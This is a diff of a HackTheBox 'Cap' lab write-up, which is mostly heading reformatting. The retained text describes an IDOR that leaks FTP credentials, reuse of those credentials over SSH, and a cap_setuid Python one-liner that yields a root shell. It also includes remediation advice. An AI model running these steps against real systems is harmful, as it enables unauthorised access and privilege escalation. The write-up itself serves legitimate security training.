@@ -3,10 +3,7 @@ title: Cap
 description: HTB Machine — IDOR to FTP creds, cap_setuid privesc
 icon: ship
 ---
-
-# Cap
-
-## Cap - HTB Machine
+# Cap - HTB Machine
 
 {% hint style="info" %}
 **TL;DR** — IDOR on `/data/{id}` → `0.pcap` leaks plaintext FTP creds (`nathan:Buck3tH4TF0RM3!`) → SSH reuse → `cap_setuid` on `python3.8` → `os.setuid(0)` → root
@@ -23,20 +20,20 @@ graph LR
     A[Enumeration] --> B["Foothold: IDOR /data/0 → FTP creds"] --> C["User: SSH reuse (nathan)"] --> D["Root: cap_setuid on python3.8"]
 ```
 
-### Skills Required
+## Skills Required
 
 * HTTP request/response basics
 * PCAP analysis (Wireshark)
 * Linux CLI navigation
 
-### Lessons Learned
+## Lessons Learned
 
 1. Authorisation ≠ authentication — a login prompt doesn't mean per-resource access is checked.
 2. FTP is plaintext — any captured session can leak creds, and reused passwords unlock everything else.
 3. `getcap -r /` is a first-class privesc check, same priority as `sudo -l`.
 4. Numeric IDs in URLs are always worth iterating — start from 0.
 
-### Tools Used
+## Tools Used
 
 | Tool             | Purpose                                                |
 | ---------------- | ------------------------------------------------------ |
@@ -45,18 +42,18 @@ graph LR
 | Wireshark        | Follow TCP stream on leaked PCAP for FTP creds         |
 | linpeas / pspy64 | Local enumeration (capabilities flagged, no cron hits) |
 
-### Resources
+## Resources
 
 * IppSec — Cap: [https://www.youtube.com/watch?v=O\_z6o2xuvlw](https://www.youtube.com/watch?v=O_z6o2xuvlw)
 * GTFOBins — Python: [https://gtfobins.github.io/gtfobins/python/](https://gtfobins.github.io/gtfobins/python/)
-* HackTricks — Linux Capabilities: [https://book.hacktricks.xyz/linux-hardening/privilege-escalation/linux-capabilities](https://book.hacktricks.xyz/linux-hardening/privilege-escalation/linux-capabilities)
+* HackTricks — Linux Capabilities: [https://hacktricks.wiki/en/index.html](https://hacktricks.wiki/en/index.html)
 * 0xdf — Cap: [https://0xdf.gitlab.io/2021/10/02/htb-cap.html](https://0xdf.gitlab.io/2021/10/02/htb-cap.html)
 
-***
+---
 
-## Enumeration
+# Enumeration
 
-### Port Scan
+## Port Scan
 
 ```sh
 echo "TARGET=<ip>" > .env && source .env
@@ -73,7 +70,7 @@ sudo nmap -sC -sV -p $PORTS $TARGET -Pn -oA recon/nmap
 | 22   | ssh     | OpenSSH 8.2p1  | No known vuln; target for cred reuse                   |
 | 80   | http    | Gunicorn/Flask | "Security Dashboard" — primary target                  |
 
-### Website - http/80
+## Website - http/80
 
 ```sh
 echo "$TARGET cap.htb" | sudo tee -a /etc/hosts
@@ -92,7 +89,7 @@ Dashboard shows logged-in user `nathan`:
 
 ***
 
-## Foothold
+# Foothold
 
 * **Vuln / CVE:** IDOR on `/data/<id>` — no per-user authorisation on PCAP downloads.
 * **Why it works:** App authenticates but never checks whether the requesting session owns the resource ID. Current session was ID 2; ID 0 is an older/other capture with real traffic.
@@ -124,12 +121,12 @@ User flag: `/home/nathan/user.txt`
 
 ***
 
-## Privilege Escalation
+# Privilege Escalation
 
 * **Vector:** `cap_setuid+ep` on `/usr/bin/python3.8`
 * **Why it works:** Capabilities grant a binary elevated privileges without full SUID. `cap_setuid` lets any process it spawns call `setuid(0)` directly.
 
-### Local Enumeration
+## Local Enumeration
 
 ```sh
 sudo -l                          # nothing
@@ -140,7 +137,7 @@ getcap -r / 2>/dev/null          # hit:
 
 ![getcap output flagging python3.8](<attachments/Cap-9.png>)
 
-### Privilege Escalation Vector
+## Privilege Escalation Vector
 
 ```sh
 python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
@@ -152,7 +149,7 @@ Root shell as `root@cap`. Root flag: `/root/root.txt`
 
 ***
 
-## Remediation
+# Remediation
 
 | Finding                    | Fix                                                                                                             |
 | -------------------------- | --------------------------------------------------------------------------------------------------------------- |
@@ -163,7 +160,7 @@ Root shell as `root@cap`. Root flag: `/root/root.txt`
 
 ***
 
-## Loot
+# Loot
 
 | User   | Secret          | Service | Found in |
 | ------ | --------------- | ------- | -------- |
@@ -172,7 +169,7 @@ Root shell as `root@cap`. Root flag: `/root/root.txt`
 * [x] user.txt — `<redacted>`
 * [x] root.txt — `<redacted>`
 
-### Guided Mode
+## Guided Mode
 
 | Nr | Question                                                          | Answer             |
 | -- | ----------------------------------------------------------------- | ------------------ |
@@ -186,7 +183,7 @@ Root shell as `root@cap`. Root flag: `/root/root.txt`
 
 ***
 
-## Reusable
+# Reusable
 
 ```sh
 # IDOR enum reflex: iterate numeric IDs from 0, not from current ID-1
@@ -199,8 +196,8 @@ getcap -r / 2>/dev/null
 python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
 ```
 
-***
+---
 
-## Proof of Pwned
+# Proof of Pwned
 
 ![HTB Pwned screen — #58459, 25 Aug 2025, Retired](<attachments/Cap-15.png>)
